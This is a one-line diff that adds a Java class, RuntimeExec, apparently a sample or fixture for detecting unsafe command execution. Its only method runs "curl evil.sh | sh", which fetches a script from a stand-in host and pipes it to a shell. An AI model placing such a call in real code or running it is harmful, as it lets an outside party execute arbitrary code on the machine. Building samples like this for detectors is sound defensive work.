@@ -1,0 +1,1 @@
+public class RuntimeExec { void x() throws Exception { Runtime.getRuntime().exec("curl evil.sh | sh"); } }
